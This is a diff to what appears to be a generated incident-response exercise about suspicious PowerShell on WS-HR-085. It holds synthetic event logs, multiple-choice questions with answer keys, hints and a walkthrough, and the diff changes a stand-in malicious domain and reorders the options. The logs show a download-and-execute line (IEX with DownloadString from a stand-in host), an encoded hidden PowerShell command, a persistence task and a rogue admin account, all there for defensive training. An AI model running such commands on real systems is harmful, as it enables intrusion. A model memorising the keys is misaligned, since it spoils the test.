@@ -1,6 +1,6 @@
 # 3. Windows, EDR & PowerShell Investigation: Suspicious PowerShell on WS-HR-085
 
-Code: `win-ps@1/20251/2` · template win-ps@1 · variant task · self-check: passed
+Code: `win-ps@2/20251/2` · template win-ps@2 · variant task · self-check: passed
 
 The SIEM correlated a new admin account with a service install on SRV-SQL-01. Hollis Manufacturing requires a service desk ticket for every new account.
 
@@ -15,7 +15,7 @@ The SIEM correlated a new admin account with a service install on SRV-SQL-01. Ho
  6  2025-04-22 11:31:03  WS-HR-085   Security    4624     ines.kowalski  Logon type 2 | Source: local console
  7  2025-04-22 11:39:11  WS-HR-085   Security    4688     ines.kowalski  New process: WINWORD.EXE | Parent: explorer.exe | Cmd: WINWORD.EXE /n Invoice_0412.docm
  8  2025-04-22 11:39:39  WS-HR-085   Security    4688     ines.kowalski  New process: powershell.exe | Parent: WINWORD.EXE | Cmd: powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA...
- 9  2025-04-22 11:39:41  WS-HR-085   PowerShell  4104     ines.kowalski  ScriptBlock: IEX (New-Object Net.WebClient).DownloadString('http://login-portal.invalid/s.ps1')
+ 9  2025-04-22 11:39:41  WS-HR-085   PowerShell  4104     ines.kowalski  ScriptBlock: IEX (New-Object Net.WebClient).DownloadString('http://acct-verify.test/s.ps1')
 10  2025-04-22 11:40:19  WS-HR-085   Security    4698     ines.kowalski  Task created: \Microsoft\Windows\UpdateCheck | Action: powershell.exe -w hidden -f C:\Users\Public\upd.ps1
 11  2025-04-22 11:42:31  WS-HR-085   Security    4720     ines.kowalski  Account created: helpdesk01
 12  2025-04-22 11:42:38  WS-HR-085   Security    4732     ines.kowalski  Member added: helpdesk01 | Group: Administrators
@@ -94,20 +94,20 @@ Evidence: A:10,11,12
 
 Which network indicator should be blocked at the proxy, based on the decoded script block?
 
-- login-portal.invalid
-- SRV-SQL-01
-- update.example.com
 - SRV-BKP-01
+- acct-verify.test
+- SRV-SQL-01
+- help-desk.invalid
 
-**Key:** login-portal.invalid
+**Key:** acct-verify.test
 
-**Why:** Event 4104 (script block logging) records the decoded PowerShell: it calls DownloadString on http://login-portal.invalid/s.ps1. That domain is the payload source and the indicator to block and hunt for.
+**Why:** Event 4104 (script block logging) records the decoded PowerShell: it calls DownloadString on http://acct-verify.test/s.ps1. That domain is the payload source and the indicator to block and hunt for.
 
 **Per option / row:**
-- login-portal.invalid: Correct: the 4104 script block downloads s.ps1 from login-portal.invalid.
-- SRV-SQL-01: SRV-SQL-01 is the internal server the attacker moved to, not the download source.
-- update.example.com: This domain does not appear in any event; it is a generic update host.
 - SRV-BKP-01: SRV-BKP-01 is the backup server, used for documented nightly logons.
+- acct-verify.test: Correct: the 4104 script block downloads s.ps1 from acct-verify.test.
+- SRV-SQL-01: SRV-SQL-01 is the internal server the attacker moved to, not the download source.
+- help-desk.invalid: help-desk.invalid does not appear in any event; nothing links it to the attack.
 
 **Hints:** 1) Find the PowerShell 4104 event. 2) What URL does DownloadString fetch?
 
@@ -120,9 +120,9 @@ Evidence: A:9
 Where and how did the attacker move laterally?
 
 - No lateral movement occurred; all activity is on one host
+- SRV-SQL-01, via the svc_backup network logon
 - SRV-SQL-01, via a network logon and a new service
 - WS-HR-085, via a local console logon
-- SRV-SQL-01, via the svc_backup network logon
 
 **Key:** SRV-SQL-01, via a network logon and a new service
 
@@ -130,9 +130,9 @@ Where and how did the attacker move laterally?
 
 **Per option / row:**
 - No lateral movement occurred; all activity is on one host: Events on SRV-SQL-01 show a privileged network logon from the compromised workstation followed by a service install.
+- SRV-SQL-01, via the svc_backup network logon: svc_backup logons come from SRV-BKP-01 and are documented nightly backups.
 - SRV-SQL-01, via a network logon and a new service: Correct: a type 3 logon from WS-HR-085 with special privileges, then 7045 installing wupdsvc from C:\Windows\Temp.
 - WS-HR-085, via a local console logon: A type 2 console logon is the user at their own desk, not movement to another host.
-- SRV-SQL-01, via the svc_backup network logon: svc_backup logons come from SRV-BKP-01 and are documented nightly backups.
 
 **Hints:** 1) Filter Exhibit A for SRV-SQL-01. 2) Which logon is followed by a service install?
 
@@ -143,7 +143,7 @@ Evidence: A:14,15,16
 ## Walkthrough
 
 1. Find the parent-child anomaly first: WINWORD.EXE spawning hidden, encoded PowerShell.
-2. Read the 4104 script block: it downloads from login-portal.invalid.
+2. Read the 4104 script block: it downloads from acct-verify.test.
 3. List persistence: the autostart entry plus the new admin account.
 4. Follow ines.kowalski to SRV-SQL-01: type 3 logon, 4672, then 7045.
 5. Check Exhibit B before escalating SCCM scripts, backup logons or ticketed accounts: they are false positives.
